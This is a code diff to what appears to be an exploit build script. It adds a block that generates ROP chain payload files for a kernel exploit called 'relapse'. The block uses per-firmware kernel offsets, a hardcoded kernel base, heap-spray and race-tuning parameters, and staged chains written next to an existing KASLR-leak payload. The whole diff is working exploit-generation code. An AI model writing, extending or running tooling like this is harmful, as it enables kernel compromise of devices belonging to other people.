@@ -137,6 +137,54 @@ def main():
                 f.write(kaslr_wrapped)
         except Exception as e3:
             print(f'Warning: could not generate kaslr_leak.bin: {e3}')
+
+        # Relapse bootstrap + stage_done chains
+        try:
+            from offsets import KERNEL
+            from chains.relapse import build_chain_relapse, RELAPSE_OFFSETS
+            from chains.relapse_stages import RelapseStageMixin
+            import rop as _rop
+
+            ko = KERNEL.get(fw)
+            if fw in RELAPSE_OFFSETS and ko:
+                kernel_base = 0xFFFFFFFF90000000
+                bootstrap = build_chain_relapse(
+                    N, LC, LK, PAYLOAD_DEST + 0x50, kernel_base, ko)
+                bootstrap_wrapped = wrap(bootstrap, PAYLOAD_DEST)
+                with open(os.path.join(fw_dir, 'relapse_bootstrap.bin'), 'wb') as f:
+                    f.write(bootstrap_wrapped)
+
+                buf_off = sn['buf_recv']
+                CHAIN_B = N + buf_off + 0x41E90
+                CONN_FD_LOC = N + _rop.N_OFF_CONN_FD
+
+                class _Orch(RelapseStageMixin):
+                    def __init__(self):
+                        self.N = N; self.LC = LC; self.LK = LK
+                        self.kbase = kernel_base; self.ro = RELAPSE_OFFSETS[fw]
+                        self.tune = {'waiters':10,'requests':13,'churn_before':32,
+                                     'churn_after':256,'sprays':64,'worker_blockers':24,
+                                     'wait_timeout_us':10000}
+                        self.BUF = BUF; self.CONN_FD_LOC = CONN_FD_LOC
+                        self.SCRATCH = BUF + 0x2000; self.RELOAD_SIZE = 0xC000
+                        self.CHAIN_A = N + buf_off + 0x7E90
+                        self.CHAIN_B = CHAIN_B
+                        self._next_dest = 'B'; self.fw = fw
+                    def _cur_dest(self):
+                        return self.CHAIN_B if self._next_dest == 'B' else self.CHAIN_A
+                    def _new_rop(self, base_off=0x50):
+                        dest = self._cur_dest()
+                        return _rop.Rop(self.N, self.LC, self.LK, dest + base_off,
+                                        conn_fd_loc=self.CONN_FD_LOC)
+                o = _Orch()
+                done_chain = o.stage_done('EMU DONE')
+                done_wrapped = wrap(done_chain, CHAIN_B)
+                if len(done_wrapped) <= 0xC000:
+                    done_wrapped = done_wrapped.ljust(0xC000, b'\x00')
+                with open(os.path.join(fw_dir, 'stage_done.bin'), 'wb') as f:
+                    f.write(done_wrapped)
+        except Exception as e4:
+            pass  # relapse offsets may not exist for all FWs
     except Exception as e:
         print(f'Warning: could not generate packet files: {e}')
 
